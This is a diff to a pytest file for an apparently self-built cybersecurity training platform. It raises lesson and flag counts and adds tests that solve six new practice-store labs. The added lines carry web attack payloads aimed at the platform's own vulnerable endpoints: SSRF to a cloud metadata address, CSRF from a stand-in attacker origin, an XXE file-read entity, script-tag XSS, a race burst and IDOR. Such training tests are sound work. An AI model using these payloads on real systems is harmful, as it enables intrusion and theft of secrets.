@@ -155,12 +155,13 @@ def test_personalized_welcome_navigation_and_real_stats(pclient):
 
     dash = c.get("/dashboard").data.decode("utf-8")
     assert "Welcome Arnab" in dash
-    assert "Lessons Viewed" in dash and "0 / 20" in dash
+    assert "Lessons Viewed" in dash and "0 / 62" in dash
     assert "Homework Completed" in dash
     assert "Achievements Earned" in dash and "0 / 8" in dash
     assert "SOC Analyst" in dash
     assert "Junior Penetration Tester" in dash
     assert "Junior Defense Specialist" in dash
+    assert "Academy Milestone Ladder" in dash
 
     # Verify all sidebar and topbar pages load 200
     for path in [
@@ -185,7 +186,7 @@ def test_personalized_welcome_navigation_and_real_stats(pclient):
     c.post("/labs/sql_injection/submit", data={"flag": app_mod.FLAGS["sql_injection"], "csrf_token": tok})
 
     dash2 = c.get("/dashboard").data.decode("utf-8")
-    assert "1 / 20" in dash2
+    assert "1 / 62" in dash2
     assert "1 / 8" in dash2
 
     # Mark notifications read
@@ -402,7 +403,7 @@ def test_thm_profile_socials_streak_milestones_and_self_reset(pclient):
 
     dash = c.get("/dashboard").data.decode("utf-8")
     assert "Daily Activity Streak" in dash
-    assert "2,700-Point Milestone Ladder" in dash
+    assert "Academy Milestone Ladder" in dash
     assert "hm-dot lvl-" in dash
     # Bottom user card links straight to /profile instead of duplicate Workspace tab
     assert 'class="user-chip " href="/profile"' in dash
@@ -444,7 +445,7 @@ def test_thm_profile_socials_streak_milestones_and_self_reset(pclient):
     assert "Apprentice" in prof2
     assert app_mod.FLAGS["idor"] in prof2
     # TryHackMe-style: ONLY solved vulnerabilities render in Solved Vulnerabilities (not unsolved pending rows)
-    assert "Solved Vulnerabilities (3 / 20)" in prof2
+    assert "Solved ROCK Bank Objectives (3 / 20)" in prof2
     assert "Insecure Direct Object Reference (IDOR)" in prof2
     assert "Not submitted yet" not in prof2
     assert "Privilege Escalation via Onboarding Form" not in prof2
@@ -1409,7 +1410,7 @@ def test_forgot_password_report_export_and_delete_account(pclient, monkeypatch):
     assert r_rep.status_code == 200
     assert "text/markdown" in (r_rep.headers.get("Content-Type") or "")
     assert "BE-A-MASTERMIND-Pentest-Report-" in (r_rep.headers.get("Content-Disposition") or "")
-    assert b"resetuser" in r_rep.data and b"0 / 20" in r_rep.data
+    assert b"resetuser" in r_rep.data and b"0 / 62" in r_rep.data
 
     # Perform forgot/reset password from a separate unauthenticated client so we also prove prior sessions revoke
     with app_mod.app.test_client() as c_fp:
@@ -1511,7 +1512,7 @@ def test_books_splunk_siem_and_proctored_practical_exams(pclient):
     assert r_dash.status_code == 200
     assert b"Academy Books Hub" in r_dash.data
     assert b"Official Role Certification Exams" in r_dash.data
-    assert b"0 / 20" in r_dash.data
+    assert b"0 / 62" in r_dash.data
 
     # 2. Books Hub & Book Detail pages render cleanly
     for path, needle in (
@@ -1743,7 +1744,7 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
     assert len(BOOKS_BY_SLUG["soc-blue-team"]["siem_modules"]) == 8
     assert len(SIEM_LABS) == 8
     assert len(BOOKS_BY_SLUG["red-team"]["bank_modules"]) == 20
-    assert len(BOOKS_BY_SLUG["red-team"]["target_modules"]) == 28
+    assert len(BOOKS_BY_SLUG["red-team"]["target_modules"]) == 34
 
     r_targets = c.get("/targets")
     assert r_targets.status_code == 200
@@ -1793,6 +1794,27 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
     captured_flags["shop_crlf_voucher"] = grab_html_flag(
         c.get("/shop/voucher?note=hi%0d%0aSet-Cookie:pwn=1").data
     )
+    captured_flags["shop_invoice_ssrf"] = c.post(
+        "/shop/api/invoice-fetch", json={"invoice_url": "http://169.254.169.254/latest/meta-data/iam"}
+    ).get_json()["flag"]
+    captured_flags["shop_csrf_address"] = c.post(
+        "/shop/account/shipping-update",
+        json={"address": "Attacker Warehouse", "payout_upi": "attacker@upi"},
+        headers={"Origin": "https://evil-promo.example"},
+    ).get_json()["flag"]
+    captured_flags["shop_flash_race"] = c.post(
+        "/shop/flash-redeem", json={"promo_drop": "DIWALI500", "burst": 5}
+    ).get_json()["flag"]
+    captured_flags["shop_order_idor"] = grab_html_flag(c.get("/shop/orders/1001").data)
+    captured_flags["shop_xml_xxe"] = grab_html_flag(
+        c.post(
+            "/shop/seller/xml-import",
+            data={"xml_payload": '<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///shop/internal/merchant-secret">]><catalog><item><sku>&xxe;</sku></item></catalog>'},
+        ).data
+    )
+    captured_flags["shop_review_xss"] = c.post(
+        "/shop/review", json={"product": "quantum-workstation", "comment": "<script>alert(1)</script>"}
+    ).get_json()["flag"]
 
     # 3. All 20 Unique NexusCorp Enterprise / API / Cloud Exploits
     c.get("/corp/login?sid=FIXED_SID_999")
@@ -1851,9 +1873,9 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
     ).get_json()["flag"]
     captured_flags["corp_git_secrets"] = grab_html_flag(c.get("/corp/build-meta/.git/HEAD").data)
 
-    # 4. Submit all 28 flags (8 CartKart + 20 NexusCorp) and confirm 28 / 28 solved
-    assert len(captured_flags) == 28
-    assert len(set(captured_flags.values())) == 28  # Every single flag is distinct!
+    # 4. Submit all 34 flags (14 CartKart + 20 NexusCorp) and confirm 34 / 34 solved
+    assert len(captured_flags) == 34
+    assert len(set(captured_flags.values())) == 34  # Every single flag is distinct!
     r_wrong = c.post(
         "/range/shop_price_tamper/submit",
         data={"csrf_token": extract_csrf(c.get("/range/shop_price_tamper").data), "flag": "FLAG{wrong}"},
@@ -1867,7 +1889,7 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
         r_ok = c.post(f"/range/{slug}/submit", data={"csrf_token": tok, "flag": flag_val}, follow_redirects=True)
         assert r_ok.status_code == 200 and b"Target Flag Verified" in r_ok.data
 
-    assert b"28 / 28" in c.get("/targets").data
+    assert b"34 / 34" in c.get("/targets").data
 
     # 5. Quick check of one Blue Team K8s & Cloud Audit lab (`soc-k8s-escape`) + Phishing headers
     r_k8s = c.post(
@@ -1893,7 +1915,7 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
         ("/labs?tab=cartkart", b"CartKart E-Commerce Store Labs"),
         ("/labs?tab=nexuscorp", b"NexusCorp Enterprise Workplace Labs"),
         ("/labs?tab=soc", b"SOC Blue Team"),
-        ("/solutions?tab=cartkart", b"CartKart 01:"),
+        ("/solutions?tab=cartkart", b"CartKart 09:"),
         ("/solutions?tab=nexuscorp", b"NexusCorp 01:"),
         ("/solutions?tab=soc", b"SOC 01:"),
     ):
@@ -1925,9 +1947,9 @@ def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
     session_cookies = [sc for sc in r_show_login.headers.getlist("Set-Cookie") if sc.startswith("rockbank_platform_session=")]
     assert session_cookies and "Expires=" not in session_cookies[0] and "Max-Age=" not in session_cookies[0]
     r_show_dash = c_show.get("/dashboard")
-    assert b"20 / 20" in r_show_dash.data
+    assert b"62 / 62" in r_show_dash.data
     assert b"top-profile-pill" in r_show_dash.data and b"@arnab.showcase" in r_show_dash.data and b"My Profile" in r_show_dash.data and b"sidebar-footer" in r_show_dash.data
-    assert b"28 / 28" in c_show.get("/targets").data
+    assert b"34 / 34" in c_show.get("/targets").data
     assert b"Certified (100%)" in c_show.get("/exams").data
 
     r_css = c_show.get("/static/css/platform.css")
